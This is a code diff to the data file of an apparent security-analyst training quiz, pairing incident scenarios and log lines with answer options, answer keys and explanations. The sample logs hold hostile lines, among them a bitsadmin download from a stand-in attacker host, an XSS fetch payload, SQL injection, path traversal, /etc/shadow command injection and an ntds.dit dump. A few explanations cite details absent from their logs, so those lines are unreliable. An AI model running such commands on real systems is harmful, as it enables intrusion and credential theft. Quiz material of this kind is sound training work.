+      answer: "Enforce strict RBAC, KMS encryption, and vaults",
       why: "Kubernetes Secrets are only base64-encoded by default and must be protected with RBAC and KMS encryption."
     },
     {
       prompt: "A user calls the helpdesk claiming to be a VP traveling abroad who lost their phone and needs MFA reset immediately to join a board call. What should the helpdesk do?",
       options: [
-        "Follow strict out-of-band identity verification (video call / manager confirmation) before resetting MFA",
-        "Reset MFA immediately so the VP isn't delayed",
-        "Disable MFA permanently on the VP's account",
-        "Email a temporary password to a personal Gmail address"
+        "Enforce strict out-of-band identity verification",
+        "Reset MFA immediately so the VP joins on time",
+        "Disable MFA permanently on the executive account",
+        "Email a temporary password to a personal Gmail"
       ],
-      answer: "Follow strict out-of-band identity verification (video call / manager confirmation) before resetting MFA",
+      answer: "Enforce strict out-of-band identity verification",
       why: "Helpdesk social engineering is a primary initial-access method used by modern ransomware affiliates."
     },
     {
       prompt: "Web server logs show thousands of requests to '/wp-login.php' and '/xmlrpc.php' from a botnet on a static marketing site built with plain HTML/CSS. What is the risk level?",
       options: [
-        "Opportunistic automated scanning noise (low risk if WordPress isn't even installed, though worth rate-limiting)",
-        "Critical active database breach requiring immediate server shutdown",
-        "Successful ransomware encryption of the static HTML files",
-        "Active Kerberoasting on the web server"
+        "Low-risk automated scanning noise on static HTML",
+        "Critical active SQL database breach in progress",
+        "Active ransomware encrypting static HTML pages",
+        "Domain controller Kerberoasting ticket theft"
       ],
-      answer: "Opportunistic automated scanning noise (low risk if WordPress isn't even installed, though worth rate-limiting)",
+      answer: "Low-risk automated scanning noise on static HTML",
       why: "Automated bots constantly spray WordPress paths across the entire IPv4 space regardless of tech stack."
     },
     {
       prompt: "An attacker exploits a race condition (TOCTOU) in a gift-card redemption API by sending 20 simultaneous requests to redeem a $50 balance 20 times. What control fixes this?",
       options: [
-        "Database transactions with row-level locking / atomic idempotency keys",
-        "Hiding the redeem button with CSS after one click",
-        "Switching from JSON to XML",
-        "Enabling CORS wildcard headers"
+        "Atomic database row locking and idempotency keys",
+        "Hiding the redeem button via CSS after one click",
+        "Switching API payloads from JSON to XML format",
+        "Enabling wildcard CORS headers on the endpoint"
       ],
-      answer: "Database transactions with row-level locking / atomic idempotency keys",
+      answer: "Atomic database row locking and idempotency keys",
       why: "Atomic database locking ensures concurrent threads cannot read the same balance before it is decremented."
     },
     {
-      prompt: "You discover an unauthorized browser extension installed across 30 corporate Chrome browsers that reads DOM contents on banking and SaaS login pages. How can IT prevent malicious extensions?",
+      prompt: "You discover an unauthorized browser extension installed across 30 corporate Chrome browsers reading DOM contents on login pages. How can IT prevent malicious extensions?",
       options: [
-        "Enforce a browser extension allowlist via MDM / Group Policy",
-        "Ask users to only install extensions with 5-star reviews",
-        "Disable JavaScript across the entire internet",
-        "Clear DNS cache every Friday"
+        "Enforce a browser extension allowlist via MDM/GPO",
+        "Ask employees to install only 5-star extensions",
+        "Disable JavaScript execution across all websites",
+        "Flush workstation DNS caches every Friday night"
       ],
-      answer: "Enforce a browser extension allowlist via MDM / Group Policy",
+      answer: "Enforce a browser extension allowlist via MDM/GPO",
       why: "Enterprise browser policies let administrators block all extensions except explicitly approved business tools."
     },
     {
       prompt: "During containment of an Active Directory breach, you reset the KRBTGT password once. Why do incident responders reset KRBTGT TWICE (at least 10 hours apart)?",
       options: [
-        "AD stores the current and previous KRBTGT password hash; resetting twice invalidates both",
-        "Active Directory ignores the first password reset command",
-        "To synchronize NTP clocks across domain controllers",
-        "It automatically uninstalls third-party EDR agents"
+        "AD keeps two KRBTGT hashes so two resets purge both",
+        "Active Directory ignores the first reset command",
+        "It synchronizes NTP clocks across domain servers",
+        "It automatically uninstalls rogue EDR sensors"
       ],
-      answer: "AD stores the current and previous KRBTGT password hash; resetting twice invalidates both",
+      answer: "AD keeps two KRBTGT hashes so two resets purge both",
       why: "Because AD keeps two password histories for KRBTGT to avoid replication glitches, two resets are required to purge stolen hashes."
     },
     {
       prompt: "A SaaS vendor notifies you that their support portal was breached and API tokens for customer integrations may have been exposed. What is your FIRST action?",
       options: [
-        "Rotate the API tokens connected to that vendor and audit logs for unauthorized API calls",
+        "Rotate vendor API tokens and audit usage logs",
         "Delete your company's entire production database",
-        "Ignore it because third-party breaches never affect customers",
-        "Post your API keys on LinkedIn to test if they still work"
+        "Ignore the notice since vendor breaches are isolated",
+        "Post your API keys publicly to test validity"
       ],
-      answer: "Rotate the API tokens connected to that vendor and audit logs for unauthorized API calls",
+      answer: "Rotate vendor API tokens and audit usage logs",
       why: "Third-party vendor breaches require immediate credential rotation and log review for downstream impact."
     },
     {
       prompt: "EDR detects 'bitsadmin.exe /transfer myjob /download /priority high http://evil.net C:\\Temp\\a.exe'. What Windows feature is being abused?",
       options: [
-        "Background Intelligent Transfer Service (BITS) for stealthy file download/persistence",
-        "BitLocker full-disk encryption",
-        "Windows Subsystem for Linux (WSL)",
-        "Remote Desktop Gateway"
+        "BITS service abused for stealthy payload download",
+        "BitLocker full-disk volume encryption management",
+        "Windows Subsystem for Linux kernel integration",
+        "Remote Desktop Gateway HTTPS tunnel encapsulation"
       ],
-      answer: "Background Intelligent Transfer Service (BITS) for stealthy file download/persistence",
+      answer: "BITS service abused for stealthy payload download",
       why: "Attackers abuse BITS jobs to download payloads asynchronously and survive reboots."
     },
     {
-      prompt: "An attacker compromises an unpatched Confluence server and installs a crypto-miner consuming 99% CPU. Why must you treat this as a full breach rather than just killing the miner process?",
+      prompt: "An attacker compromises an unpatched Confluence server and installs a crypto-miner consuming 99% CPU. Why must you treat this as a full breach rather than just killing the miner?",
       options: [
-        "The initial RCE vulnerability remains open and attackers often sell access or drop secondary backdoors",
-        "Crypto-miners permanently melt CPU silicon within 5 minutes",
-        "Killing the process deletes the Linux kernel",
-        "Miners automatically encrypt all S3 buckets on exit"
+        "The initial RCE remains open with likely backdoors",
+        "Crypto-miners permanently melt CPU silicon fast",
+        "Killing the miner process deletes the Linux kernel",
+        "Miners automatically wipe S3 buckets upon exit"
       ],
-      answer: "The initial RCE vulnerability remains open and attackers often sell access or drop secondary backdoors",
+      answer: "The initial RCE remains open with likely backdoors",
       why: "A crypto-miner proves an attacker achieved remote code execution and could have pivoted deeper."
     },
     {
       prompt: "You find an attacker used 'ntdsutil.exe \"ac i ntds\" \"ifm\" \"create full C:\\Temp\"' on a domain controller. What did they just extract?",
       options: [
-        "A copy of the Active Directory database (ntds.dit) containing all domain password hashes",
-        "The DHCP lease table for guest Wi-Fi",
-        "IIS web server access logs",
-        "Windows Update cache files"
+        "Active Directory ntds.dit database password hashes",
+        "Guest wireless network DHCP lease allocations",
+        "Microsoft IIS web server HTTP access log files",
+        "Local Windows Update offline installer packages"
       ],
-      answer: "A copy of the Active Directory database (ntds.dit) containing all domain password hashes",
+      answer: "Active Directory ntds.dit database password hashes",
       why: "Abusing ntdsutil's Install From Media (IFM) feature creates a clean copy of ntds.dit for offline hash dumping."
     },
     {
       prompt: "A web developer enables 'Access-Control-Allow-Origin: *' along with 'Access-Control-Allow-Credentials: true' on an authenticated API. What risk does this create?",
       options: [
-        "Malicious websites can make cross-origin requests reading sensitive authenticated user data",
-        "It blocks legitimate mobile app users from logging in",
-        "It disables HTTPS certificate validation",
-        "It exposes local SSH private keys"
+        "Malicious sites can read authenticated API data",
+        "It blocks legitimate mobile app users from login",
+        "It disables TLS certificate validation globally",
+        "It exposes local server SSH private key files"
       ],
-      answer: "Malicious websites can make cross-origin requests reading sensitive authenticated user data",
+      answer: "Malicious sites can read authenticated API data",
       why: "Overly permissive CORS policies allow hostile origins to read authenticated API responses."
     },
     {
-      prompt: "Security alerts show a spike in DNS NXDOMAIN (non-existent domain) responses from a single workstation querying random 18-character '.xyz' domains. What is likely running on that host?",
+      prompt: "Security alerts show a spike in DNS NXDOMAIN responses from a single workstation querying random 18-character '.xyz' domains. What is likely running on that host?",
       options: [
-        "Malware using a Domain Generation Algorithm (DGA) to locate its C2 server",
-        "A user mistyping URLs 500 times per minute",
-        "Normal Windows Time synchronization",
-        "Automated SSL certificate renewal"
+        "Malware using a Domain Generation Algorithm (DGA)",
+        "A user mistyping web URLs 500 times per minute",
+        "Routine Windows Time clock synchronization jobs",
+        "Automated TLS wildcard certificate renewals"
       ],
-      answer: "Malware using a Domain Generation Algorithm (DGA) to locate its C2 server",
+      answer: "Malware using a Domain Generation Algorithm (DGA)",
       why: "DGA malware generates hundreds of pseudo-random domains daily, causing high NXDOMAIN spikes until it hits the active C2 domain."
     },
     {
       prompt: "An attacker gains access to a CI/CD pipeline and injects a step that prints masked GitHub Actions secrets to base64 in the public build log. What must happen immediately?",
       options: [
-        "Revoke and rotate every secret accessible to that workflow and audit usage",
-        "Delete the build log—once deleted, leaked secrets are safe",
-        "Rename the GitHub branch",
-        "Switch from YAML to JSON"
+        "Revoke and rotate every exposed workflow secret",
+        "Delete the build log so encoded secrets stay safe",
+        "Rename the affected GitHub repository branch",
+        "Convert the workflow file from YAML into JSON"
       ],
-      answer: "Revoke and rotate every secret accessible to that workflow and audit usage",
+      answer: "Revoke and rotate every exposed workflow secret",
       why: "Any secret printed (even encoded) in a CI log must be rotated immediately."
     },
     {
-      prompt: "During an incident, your primary Windows domain controllers are encrypted, and you need to restore AD from backup. What critical step prevents re-introducing the attacker's backdoors?",
+      prompt: "During an incident, your primary Windows domain controllers are encrypted, and you need to restore AD from backup. What critical step prevents re-introducing backdoors?",
       options: [
-        "Perform an authoritative restore from a backup dated BEFORE the initial compromise, then reset KRBTGT twice",
-        "Restore yesterday's backup taken during the encryption phase",
+        "Restore pre-compromise backup and reset KRBTGT twice",
+        "Restore yesterday's backup taken during encryption",
         "Keep all existing Domain Admin passwords unchanged",
-        "Disable Windows Firewall on the restored DC"
+        "Disable Windows Firewall on the restored servers"
       ],
-      answer: "Perform an authoritative restore from a backup dated BEFORE the initial compromise, then reset KRBTGT twice",
+      answer: "Restore pre-compromise backup and reset KRBTGT twice",
       why: "Restoring a pre-compromise clean backup and resetting KRBTGT prevents lingering persistence."
     },
     {
       prompt: "A user reports receiving a password reset SMS code they didn't request, followed by their phone suddenly losing cellular signal ('SOS Only'). What attack is happening?",
       options: [
-        "SIM Swapping / carrier port-out hijack",
-        "Bluetooth BlueBorne exploit",
-        "Wi-Fi Evil Twin attack",
-        "GPS spoofing"
+        "Carrier SIM swapping mobile number hijack",
+        "Proximity Bluetooth BlueBorne kernel exploit",
+        "Local coffee shop Wi-Fi Evil Twin rogue AP",
+        "Satellite GPS location spoofing interference"
       ],
-      answer: "SIM Swapping / carrier port-out hijack",
+      answer: "Carrier SIM swapping mobile number hijack",
       why: "Sudden loss of cellular service paired with MFA reset alerts signals an attacker ported the victim's phone number to a new SIM."
     },
     {
       prompt: "You discover an internal Git server is exposed to the internet without authentication, and threat intel shows it was indexed by Shodan 3 days ago. What do you assume?",
       options: [
-        "All code, commit history, and hardcoded secrets in those repos have been scraped and compromised",
-        "Nobody found it because the URL wasn't linked on Google",
-        "Only the latest commit is visible to external scanners",
-        "Shodan automatically patches exposed servers"
+        "All exposed code and secrets have been compromised",
+        "Nobody found it without a Google search link",
+        "Only the single most recent commit was visible",
+        "Shodan automatically restricts exposed servers"
       ],
-      answer: "All code, commit history, and hardcoded secrets in those repos have been scraped and compromised",
+      answer: "All exposed code and secrets have been compromised",
       why: "Internet-wide scanners and automated bots index and clone exposed services within hours."
     },
     {
       prompt: "A server is compromised via Server-Side Template Injection (SSTI) when user input '{{7*7}}' renders as '49' in a web page. Why is SSTI critical?",
       options: [
-        "Attackers can break out of template sandboxes to achieve full Remote Code Execution (RCE)",
-        "It only changes the font size on the page",
-        "It deletes browser cookies for that single tab",
-        "It causes a harmless 404 error"
+        "Attackers can escape sandboxes for full RCE",
+        "It only alters frontend CSS font sizes briefly",
+        "It clears session cookies for that single tab",
+        "It triggers a harmless HTTP 404 page error"
       ],
-      answer: "Attackers can break out of template sandboxes to achieve full Remote Code Execution (RCE)",
+      answer: "Attackers can escape sandboxes for full RCE",
       why: "Template engines (Jinja2, Twig, Freemarker) can invoke underlying OS classes if user input is concatenated directly into templates."
     },
     {
-      prompt: "Your team finishes a major incident response and realizes log retention on critical firewalls was only 48 hours, hiding the attacker's initial entry 10 days earlier. Where is this addressed?",
+      prompt: "Your team finishes a major incident response and realizes firewall log retention was only 48 hours, hiding the attacker's initial entry 10 days earlier. Where is this addressed?",
       options: [
-        "Lessons Learned / Post-Incident Review to update logging architecture and retention policies",
-        "Containment phase of the current ticket",
-        "Deleting the remaining 48 hours of logs",
-        "Disabling firewall alerts to save storage"
+        "Lessons Learned updating log retention policies",
+        "Initial Containment phase of the current ticket",
+        "Purging the remaining 48 hours of firewall logs",
+        "Disabling firewall alerts to conserve storage"
       ],
-      answer: "Lessons Learned / Post-Incident Review to update logging architecture and retention policies",
+      answer: "Lessons Learned updating log retention policies",
       why: "Identifying visibility gaps and upgrading telemetry retention is a core output of Lessons Learned."
     },
     {
-      prompt: "An attacker uses 'schtasks /create /tn \"WindowsUpdateCheck\" /tr \"C:\\ProgramData\\svchost.exe\" /sc onstart /ru SYSTEM' on a compromised host. What two tactics are combined here?",
+      prompt: "An attacker uses 'schtasks /create /tn \"WindowsUpdateCheck\" /tr \"C:\\ProgramData\\svchost.exe\" /sc onstart /ru SYSTEM' on a compromised host. What tactics are combined here?",
       options: [
-        "Persistence and Privilege Escalation (running as SYSTEM at startup) with Masquerading",
-        "Reconnaissance and Resource Development",
-        "Exfiltration and Defacement",
-        "Credential Access and Packet Sniffing"
+        "Persistence, Privilege Escalation, and Masquerading",
+        "Active Reconnaissance and Resource Development",
+        "Data Exfiltration and Public Website Defacement",
+        "Credential Dumping and Network Packet Sniffing"
       ],
-      answer: "Persistence and Privilege Escalation (running as SYSTEM at startup) with Masquerading",
+      answer: "Persistence, Privilege Escalation, and Masquerading",
       why: "Naming a binary 'svchost.exe' in ProgramData and scheduling it to run at boot as SYSTEM blends masquerading, persistence, and SYSTEM execution."
     }
   ],
@@ -1808,1802 +1808,2302 @@ const DATA = {
       source: "Apache Access Log",
       log: `185.220.101.4 - - [20/Dec/2026:14:12:09 +0000] "GET /products.php?id=1%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1" 200 4812`,
       options: [
-        "SQL Injection Attempt",
-        "Directory Traversal",
-        "Normal Search Query",
-        "Cross-Site Scripting (XSS)"
+        "SQL Injection UNION SELECT database query attempt",
+        "Directory traversal reading local system files",
+        "Routine storefront product catalog search query",
+        "Reflected Cross-Site Scripting session cookie theft"
       ],
-      answer: "SQL Injection Attempt",
+      answer: "SQL Injection UNION SELECT database query attempt",
       why: "The URL parameter injects 'UNION SELECT username,password FROM users--' to extract database credentials."
     },
     {
       source: "Linux /var/log/auth.log",
       log: `Dec 20 09:00:01 web01 CRON[14210]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)`,
       options: [
-        "Normal Scheduled Cron Job",
-        "Remote SSH Brute Force",
-        "Kernel Panic / Crash",
-        "Reverse Shell Connection"
+        "Routine scheduled root cron job session execution",
+        "External SSH password brute-force login attempt",
+        "Linux kernel panic memory allocation crash dump",
+        "Outbound interactive netcat reverse shell tunnel"
       ],
-      answer: "Normal Scheduled Cron Job",
+      answer: "Routine scheduled root cron job session execution",
       why: "Standard Linux cron daemon opening a routine scheduled session as root."
     },
     {
       source: "Nginx Access Log",
       log: `91.132.44.19 - - [20/Dec/2026:16:04:51 +0000] "GET /download?file=../../../../../../etc/passwd HTTP/1.1" 200 2190`,
       options: [
-        "Directory / Path Traversal",
-        "ARP Spoofing",
-        "DNS Amplification",
-        "Normal Static Asset Load"
+        "Directory path traversal reading /etc/passwd",
+        "Local subnet ARP cache poisoning interception",
+        "Volumetric DNS amplification reflection attack",
+        "Routine static frontend image asset download"
       ],
-      answer: "Directory / Path Traversal",
+      answer: "Directory path traversal reading /etc/passwd",
       why: "Repeated '../' sequences escape the web root to read '/etc/passwd' (and returned HTTP 200!)."
     },
     {
       source: "Windows Security Event Log (ID 4625)",
       log: `EventID=4625 | AccountName=Administrator | SourceIP=10.10.4.88 | LogonType=3 | FailureReason=Unknown user name or bad password (x340 in 60s)`,
       options: [
-        "SMB / Network Password Brute Force",
-        "Successful Interactive Desktop Login",
-        "Group Policy Refresh",
-        "Windows Defender Signature Update"
+        "Automated SMB network password brute-force burst",
+        "Successful interactive workstation console logon",
+        "Scheduled Active Directory Group Policy refresh",
+        "Routine Windows Defender signature definition sync"
       ],
-      answer: "SMB / Network Password Brute Force",
+      answer: "Automated SMB network password brute-force burst",
       why: "Event ID 4625 is a failed logon; 340 LogonType 3 (network) failures in 60 seconds indicates automated password guessing."
     },
     {
       source: "Firewall Traffic Log",
       log: `SRC=10.20.5.14 DST=8.8.8.8 PROTO=UDP SPT=54122 DPT=53 ACTION=ALLOW BYTES=74`,
       options: [
-        "Normal Outbound DNS Lookup",
-        "Outbound RDP Exfiltration",
-        "Inbound Port Scan",
-        "ICMP Ping Flood"
+        "Routine outbound UDP DNS name resolution lookup",
+        "Unauthorized outbound RDP desktop exfiltration",
+        "External perimeter horizontal TCP port scan sweep",
+        "Volumetric ICMP echo ping flood denial of service"
       ],
-      answer: "Normal Outbound DNS Lookup",
+      answer: "Routine outbound UDP DNS name resolution lookup",
       why: "A tiny 74-byte UDP packet to 8.8.8.8 on port 53 is a routine DNS resolution request."
     },
     {
       source: "Web Application Firewall (WAF)",
       log: `client_ip=45.33.12.90 method=POST uri=/comment body="user=<script>fetch('http://evil.co)<\/script>"`,
       options: [
-        "Stored Cross-Site Scripting (XSS)",
-        "LDAP Injection",
-        "SYN Flood",
-        "Valid HTML Formatting"
+        "Stored Cross-Site Scripting cookie theft payload",
+        "Active Directory LDAP filter injection exploit",
+        "Volumetric TCP SYN flood connection exhaustion",
+        "Valid user comment HTML rich-text formatting"
       ],
-      answer: "Stored Cross-Site Scripting (XSS)",
+      answer: "Stored Cross-Site Scripting cookie theft payload",
       why: "Injecting a <script> tag that exfiltrates 'document.cookie' via POST is an XSS payload."
     },
     {
       source: "Windows Security Event Log (ID 1102)",
       log: `EventID=1102 | SubjectUserName=svc_backup | Message="The audit log was cleared."`,
       options: [
-        "Defense Evasion / Anti-Forensics",
-        "Normal Log Rotation",
-        "User Password Reset",
-        "Printer Spooler Restart"
+        "Defense evasion wiping Windows Security audit logs",
+        "Routine automated SIEM log archive rotation job",
+        "Standard helpdesk user password reset confirmation",
+        "Scheduled Windows Print Spooler service restart"
       ],
-      answer: "Defense Evasion / Anti-Forensics",
+      answer: "Defense evasion wiping Windows Security audit logs",
       why: "Event ID 1102 indicates someone manually wiped the Windows Security audit log to cover tracks."
     },
     {
       source: "Sysmon Process Creation (Event ID 1)",
       log: `ParentImage=C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE | Image=C:\\Windows\\System32\\cmd.exe | CommandLine=cmd.exe /c powershell -nop -w hidden -enc JABj...`,
       options: [
-        "Malicious Office Macro Execution",
-        "Normal Spellcheck Background Task",
-        "Windows Update Installer",
-        "PDF Export Routine"
+        "Malicious Office macro launching encoded PowerShell",
+        "Routine Microsoft Word background spellcheck task",
+        "Automated Windows Update cumulative patch installer",
+        "Standard Office document PDF export background job"
       ],
-      answer: "Malicious Office Macro Execution",
+      answer: "Malicious Office macro launching encoded PowerShell",
       why: "Microsoft Word spawning cmd.exe and a hidden, base64-encoded PowerShell window is classic macro malware."
     },
     {
       source: "Linux /var/log/auth.log",
       log: `Dec 20 11:30:14 app02 sshd[9912]: Accepted publickey for ubuntu from 10.0.1.5 port 51922 ssh2: RSA SHA256:k8LmN...`,
       options: [
-        "Authorized SSH Key Login",
-        "Failed Root Password Attack",
-        "Buffer Overflow Crash",
-        "Unauthorized Telnet Session"
+        "Authorized SSH public-key logon from jump host",
+        "Failed external root password brute-force attack",
+        "Linux SSH daemon memory buffer overflow crash",
+        "Unauthorized cleartext Telnet remote shell login"
       ],
-      answer: "Authorized SSH Key Login",
+      answer: "Authorized SSH public-key logon from jump host",
       why: "Standard public-key SSH authentication from an internal jump-host IP (10.0.1.5)."
     },
     {
       source: "Firewall Egress Log",
       log: `SRC=10.20.8.105 DST=198.51.100.77 PROTO=TCP SPT=49811 DPT=4444 ACTION=ALLOW BYTES=184920`,
       options: [
-        "Suspicious Outbound C2 / Reverse Shell (Port 4444)",
-        "Normal HTTPS Web Browsing",
-        "Internal File Print Job",
-        "NTP Time Sync"
+        "Outbound C2 reverse shell connection on port 4444",
+        "Routine encrypted HTTPS web browser page load",
+        "Internal network laser printer spooler submission",
+        "Automated NTP network clock synchronization sync"
       ],
-      answer: "Suspicious Outbound C2 / Reverse Shell (Port 4444)",
+      answer: "Outbound C2 reverse shell connection on port 4444",
       why: "Outbound traffic to an external IP on TCP 4444 (default Metasploit handler port) strongly indicates a reverse shell."
     },
     {
       source: "Apache Access Log",
       log: `10.1.2.40 - - [20/Dec/2026:12:00:05 +0000] "GET /healthz HTTP/1.1" 200 15 "-" "kube-probe/1.29"`,
       options: [
-        "Normal Kubernetes Health Check",
-        "Nikto Vulnerability Scan",
-        "Command Injection",
-        "Credential Stuffing"
+        "Routine Kubernetes cluster liveness health probe",
+        "Automated Nikto web server vulnerability scanner",
+        "OS command injection shell execution attempt",
+        "Distributed botnet credential stuffing login wave"
       ],
-      answer: "Normal Kubernetes Health Check",
+      answer: "Routine Kubernetes cluster liveness health probe",
       why: "Internal cluster IP querying '/healthz' with the 'kube-probe' user-agent is standard container orchestration health monitoring."
     },
     {
       source: "Web Access Log",
       log: `203.0.113.55 - - [20/Dec/2026:18:22:10 +0000] "GET /ping.php?host=127.0.0.1;cat%20/etc/shadow HTTP/1.1" 500 312`,
       options: [
-        "OS Command Injection Attempt",
-        "Cross-Site Request Forgery",
-        "Normal ICMP Ping Test",
-        "SSL Handshake Timeout"
+        "OS command injection chaining cat /etc/shadow",
+        "Cross-Site Request Forgery state-changing request",
+        "Routine network administrator ICMP latency check",
+        "Transient TLS handshake certificate timeout error"
       ],
-      answer: "OS Command Injection Attempt",
+      answer: "OS command injection chaining cat /etc/shadow",
       why: "Using a semicolon ';' to chain 'cat /etc/shadow' onto a host parameter is OS command injection."
     },
     {
       source: "AWS CloudTrail",
       log: `eventName=StopLogging | userIdentity.arn=arn:aws:iam::123456789012:user/temp-contractor | sourceIPAddress=185.100.87.202`,
       options: [
-        "Attacker Disabling Cloud Audit Trail",
-        "Routine S3 Bucket Cleanup",
-        "Auto-Scaling Group Scale-In",
-        "Normal IAM Password Rotation"
+        "Attacker disabling CloudTrail audit trail logging",
+        "Routine S3 storage bucket lifecycle cleanup task",
+        "Automated EC2 Auto Scaling group scale-in event",
+        "Standard IAM console user password rotation job"
       ],
-      answer: "Attacker Disabling Cloud Audit Trail",
+      answer: "Attacker disabling CloudTrail audit trail logging",
       why: "Calling CloudTrail 'StopLogging' blinds defenders to subsequent cloud actions—a critical severity event."
     },
     {
       source: "DNS Query Log",
       log: `client=10.15.2.9 query=github.com type=A response=140.82.112.6`,
       options: [
-        "Normal Developer API DNS Resolution",
-        "DGA Malware Beaconing",
-        "DNS Zone Transfer Attack",
-        "ARP Cache Poisoning"
+        "Routine developer API DNS A-record name lookup",
+        "Malware Domain Generation Algorithm C2 beacon",
+        "Unauthorized authoritative DNS zone transfer",
+        "Local VLAN ARP spoofing gateway redirection"
       ],
-      answer: "Normal Developer API DNS Resolution",
+      answer: "Routine developer API DNS A-record name lookup",
       why: "Standard A-record lookup for github.com resolving to GitHub's official IP space."
     },
     {
       source: "Web Access Log",
       log: `77.88.5.12 - - [20/Dec/2026:03:14:02 +0000] "GET /.env HTTP/1.1" 404 162 "-" "python-requests/2.31.0"`,
       options: [
-        "Automated Recon Scanning for Exposed Secrets",
-        "Normal Browser Favicon Request",
-        "Internal Backup Script",
-        "Valid OAuth Callback"
+        "Automated recon bot scanning for exposed .env keys",
+        "Routine web browser website favicon icon fetch",
+        "Internal disaster recovery database backup script",
+        "Valid third-party OAuth callback token redirect"
       ],
-      answer: "Automated Recon Scanning for Exposed Secrets",
+      answer: "Automated recon bot scanning for exposed .env keys",
       why: "Automated Python bots scan web servers for '/.env' files hoping to steal database and API keys."
     },
     {
       source: "Windows Security Event Log (ID 4720)",
       log: `EventID=4720 | SubjectUserName=IIS_APPPOOL\\DefaultAppPool | TargetUserName=sysadmin_backup | Message="A user account was created."`,
       options: [
-        "Web Shell Creating a Rogue Local Admin",
-        "HR Onboarding Automation",
-        "Windows Feature Update",
-        "Normal User Password Change"
+        "Web shell creating rogue local administrator user",
+        "Automated HR new-hire account provisioning sync",
+        "Scheduled Windows cumulative feature update task",
+        "Standard employee self-service password reset"
       ],
-      answer: "Web Shell Creating a Rogue Local Admin",
+      answer: "Web shell creating rogue local administrator user",
       why: "An IIS web application pool account should never create new Windows user accounts; this indicates web server compromise."
     },
     {
       source: "Linux /var/log/syslog",
       log: `Dec 20 04:00:02 db01 systemd[1]: Starting Daily apt download activities...`,
       options: [
-        "Normal Unattended Package Check",
-        "Rootkit Kernel Module Load",
-        "Data Exfiltration via FTP",
-        "Fork Bomb DoS"
+        "Routine scheduled Ubuntu apt package cache check",
+        "Malicious kernel rootkit module load persistence",
+        "Unauthorized bulk database exfiltration over FTP",
+        "Local process fork-bomb denial of service crash"
       ],
-      answer: "Normal Unattended Package Check",
+      answer: "Routine scheduled Ubuntu apt package cache check",
       why: "Routine Ubuntu/Debian systemd timer checking for package updates."
     },
     {
       source: "Proxy Outbound Log",
       log: `user=jdoe url=https://transfer.sh method=PUT bytes_out=492810240`,
       options: [
-        "Large Unauthorized Data Exfiltration",
-        "Normal Windows Telemetry",
-        "Receiving an Email Attachment",
-        "Zoom Video Call"
+        "Large 492 MB unauthorized database exfiltration",
+        "Routine Windows OS diagnostic telemetry upload",
+        "Standard inbound email attachment download scan",
+        "Encrypted corporate Zoom video conference stream"
       ],
-      answer: "Large Unauthorized Data Exfiltration",
+      answer: "Large 492 MB unauthorized database exfiltration",
       why: "Uploading a ~492 MB compressed archive ('finance_db_dump.7z') via HTTP PUT to a public file-sharing site indicates exfiltration."
     },
     {
       source: "SSH Auth Log",
       log: `Dec 20 19:45:11 bast01 sshd[3104]: Failed password for invalid user admin from 45.155.205.9 port 44192 ssh2`,
       options: [
-        "External SSH Scan / Invalid User Probe",
-        "Successful SFTP File Upload",
-        "Local Console Reboot",
-        "DHCP Lease Expiration"
+        "External SSH scanner probing invalid admin user",
+        "Authorized SFTP nightly financial file transfer",
+        "Local data center console reboot maintenance",
+        "Internal subnet DHCP IP lease expiration notice"
       ],
-      answer: "External SSH Scan / Invalid User Probe",
+      answer: "External SSH scanner probing invalid admin user",
       why: "External IP attempting to log in as non-existent user 'admin' over SSH."
     },
     {
       source: "Windows Security Event Log (ID 4624)",
       log: `EventID=4624 | AccountName=cameryn | LogonType=2 | WorkstationName=CORP-LT-09 | Time=08:58:12`,
       options: [
-        "Normal Interactive Workstation Login",
-        "Pass-the-Hash Remote Attack",
-        "Kerberoasting Ticket Request",
-        "Audit Policy Tampering"
+        "Routine interactive local workstation logon",
+        "Lateral Pass-the-Hash remote NTLM network logon",
+        "Active Directory Kerberoasting TGS ticket dump",
+        "Defense evasion tampering with audit policies"
       ],
-      answer: "Normal Interactive Workstation Login",
+      answer: "Routine interactive local workstation logon",
       why: "Event ID 4624 with LogonType 2 at 8:58 AM is a standard local keyboard/screen sign-in."
-    }
-    ,{
+    },
+    {
       source: "Kubernetes Audit Log",
       log: `{"verb":"create","objectRef":{"resource":"pods","namespace":"kube-system","name":"debug-priv"},"user":{"username":"system:serviceaccount:default:web-sa"},"requestObject":{"spec":{"hostPID":true,"containers":[{"securityContext":{"privileged":true}}]}}}`,
       options: [
-        "Privileged Pod Creation / Container Escape Attempt",
-        "Normal Horizontal Pod Autoscaler Scale-Up",
-        "Routine CoreDNS ConfigMap Reload",
-        "Scheduled etcd Snapshot Backup"
+        "Privileged pod creation container escape attempt",
+        "Routine Horizontal Pod Autoscaler replica scale",
+        "Scheduled CoreDNS ConfigMap cluster reload",
+        "Automated etcd database snapshot backup job"
       ],
-      answer: "Privileged Pod Creation / Container Escape Attempt",
+      answer: "Privileged pod creation container escape attempt",
       why: "A default namespace service account creating a privileged pod with 'hostPID: true' inside 'kube-system' is a classic cluster takeover vector."
     },
     {
       source: "Zeek DNS Log",
       log: `ts=1734730112.44 id.orig_h=10.12.4.19 id.resp_h=10.12.0.2 proto=udp query=wpad.corp.local qtype_name=A rcode_name=NXDOMAIN`,
       options: [
-        "Normal Windows Proxy Auto-Discovery (WPAD) Query",
-        "Active BGP Route Hijack",
-        "SQL Injection over DNS",
-        "Outbound Ransomware Key Exchange"
+        "Routine Windows Proxy Auto-Discovery DNS query",
+        "Active upstream ISP BGP routing table hijack",
+        "Blind SQL Injection tunneled over DNS queries",
+        "Outbound ransomware encryption key exchange"
       ],
-      answer: "Normal Windows Proxy Auto-Discovery (WPAD) Query",
+      answer: "Routine Windows Proxy Auto-Discovery DNS query",
       why: "Windows clients routinely query 'wpad.corp.local' on startup to check for proxy settings, often receiving NXDOMAIN if WPAD isn't deployed."
     },
     {
       source: "AWS GuardDuty Finding",
       log: `Type: Stealth:IAMUser/CloudTrailLoggingDisabled | Principal: arn:aws:iam::991028374650:user/dev-intern | RemoteIP: 185.220.102.8 (Tor Exit Node)`,
       options: [
-        "Defense Evasion via Tor Exit Node",
-        "Normal AWS Organizations Billing Sync",
-        "Routine CloudFormation Stack Drift Check",
-        "Automated S3 Glacier Archive Transition"
+        "Defense evasion disabling logs from Tor exit IP",
+        "Routine AWS Organizations monthly billing sync",
+        "Scheduled CloudFormation template drift check",
+        "Automated S3 Glacier cold archive transition"
       ],
-      answer: "Defense Evasion via Tor Exit Node",
+      answer: "Defense evasion disabling logs from Tor exit IP",
